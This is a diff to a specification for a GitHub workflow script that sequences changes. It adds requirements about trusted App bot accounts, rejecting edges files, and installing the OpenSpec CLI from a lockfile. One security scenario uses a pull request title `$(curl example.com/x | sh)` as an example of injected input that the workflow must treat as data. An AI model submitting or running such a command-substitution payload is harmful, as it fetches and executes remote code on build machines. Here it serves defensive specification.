@@ -596,13 +596,22 @@ association.`
 The script SHALL count as a writer the bot account `<slug>[bot]` of each
 App whose slug the workflow's `trusted-apps` setting lists, for the issues
 and pull requests that bot opens and the reviews it submits. It SHALL
-count no other App's bot account.
+count no other App's bot account. Where GitHub's GraphQL API gives an
+author's login without `[bot]`, the script SHALL take the author as the
+bot account `<login>[bot]` only when its `__typename` is `Bot`.
 
 #### Scenario: An App the workflow does not list is no writer
 
 - **WHEN** the workflow's `trusted-apps` setting lists only `octo-agent`,
   and `zed-app[bot]` opened #131
 - **THEN** #131 counts as opened by no writer
+
+#### Scenario: A person whose login is a trusted App's slug is no App
+
+- **WHEN** the workflow's `trusted-apps` setting lists `octo-agent`, and
+  the user `octo-agent`, whose GraphQL `__typename` is `User` and who has
+  no write access, opened #134
+- **THEN** #134 counts as opened by no writer
 
 ### Requirement: The trusted Apps are read from the default branch's workflow
 
@@ -1023,7 +1032,9 @@ that change, as the model step finds. To help it, the script SHALL print,
 for each pair of changes, the
 backticked names that both changes'
 `tasks.md` files hold. The script SHALL take the model step's edges only
-with a reason each, and refuse the whole set when any edge has no reason.
+with a reason each, and when any edge has no reason, refuse the whole
+edges file, publishing none of its edges and counting none of its pairs
+as checked.
 
 #### Scenario: The script points the model step at shared names
 
@@ -1036,8 +1047,8 @@ with a reason each, and refuse the whole set when any edge has no reason.
 
 - **WHEN** the model step's edges include `octo/app claim-retries` after
   `octo/app add-claims-table` with an empty reason
-- **THEN** the script publishes none of that set's edges, and says which
-  edge it refused
+- **THEN** the script publishes none of that file's edges, counts none of
+  its pairs as checked, and says which edge it refused
 
 ### Requirement: The order's issue records which pairs were checked
 
@@ -1980,10 +1991,9 @@ run that the previous dispatch started has finished.
 
 ### Requirement: The workflow runs no code from a pull request
 
-The workflow SHALL run only the script, from the shared-skills commit that
-`setup-ci` writes into the workflow file, and the OpenSpec CLI at the
-version that file pins, reading pull requests' files as
-data. A run that holds a write token or a secret SHALL NOT check out or
+The workflow SHALL run only two programs, each reading pull requests'
+files as data: the script, from the shared-skills commit that `setup-ci`
+writes into the workflow file, and the OpenSpec CLI. A run that holds a write token or a secret SHALL NOT check out or
 run code from a pull request's head. It
 SHALL hand event fields and dispatch inputs to the script only through
 environment variables or files, never inside a command line.
@@ -2000,6 +2010,21 @@ environment variables or files, never inside a command line.
 - **WHEN** a pull request's title is `$(curl example.com/x | sh)`
 - **THEN** the run hands the title to the script as data and runs nothing
   from it
+
+### Requirement: The workflow installs the OpenSpec CLI from the skill's lockfile
+
+The workflow SHALL install the OpenSpec CLI with `npm ci` from the
+lockfile the sequencer skill holds at the shared-skills commit that
+`setup-ci` writes into the workflow file. That lockfile fixes the
+version and integrity hash of the CLI and of each package it depends on.
+
+#### Scenario: A newer release of a CLI dependency is not installed
+
+- **WHEN** a package the CLI depends on publishes a release that the
+  CLI's declared range for it allows, and the lockfile names an older
+  release
+- **THEN** the workflow installs the older release the lockfile names,
+  checked against its integrity hash
 
 ### Requirement: order --json names an item by repository and number
 
@@ -2018,9 +2043,10 @@ the order holds only items of the repository the script runs in.
 ### Requirement: publish takes an edges file only when each change names the repository publish runs in
 
 `publish` SHALL take an edges file only when it names both changes of
-each edge as `<owner>/<repo> <name>`, with the repository `publish` runs
-in, and otherwise SHALL publish none of its edges. Each change carries
-its repository, as each item does in `order --json`, so that `publish`
+each edge and each checked pair as `<owner>/<repo> <name>`, where
+`<owner>/<repo>` is the repository `publish` runs in, and otherwise SHALL publish none of its
+edges and count none of its pairs as checked. Each change carries its
+repository, as each item does in `order --json`, so that `publish`
 catches an edges file sent to the wrong repository.
 
 #### Scenario: An edges file naming a change without its repository is refused
@@ -2028,15 +2054,23 @@ catches an edges file sent to the wrong repository.
 - **WHEN** `publish` runs in `octo/app` with an edges file whose edge
   names its two changes as `claim-retries` and `add-claims-table`, with
   no repository, where `octo/app claim-retries` would name the first
-- **THEN** `publish` publishes none of that file's edges, and says which
-  edge it refused
+- **THEN** `publish` publishes none of that file's edges, counts none of
+  its pairs as checked, and says which edge it refused
 
 #### Scenario: An edges file for another repository is refused
 
 - **WHEN** `publish` runs in `octo/app` with an edges file whose edge
   names `octo/lib claim-retries` and `octo/lib add-claims-table`
-- **THEN** it publishes none of that file's edges, and says which edge
-  names another repository
+- **THEN** it publishes none of that file's edges, counts none of its
+  pairs as checked, and says which edge names another repository
+
+#### Scenario: An edges file whose pair names another repository is refused
+
+- **WHEN** `publish` runs in `octo/app` with an edges file that gives no
+  edge and checks one pair, `octo/lib claim-retries` with
+  `octo/app add-claims-table`
+- **THEN** it counts no pair as checked, and says which pair names
+  another repository
 
 ### Requirement: The script prints the order for callers without editing anything
 
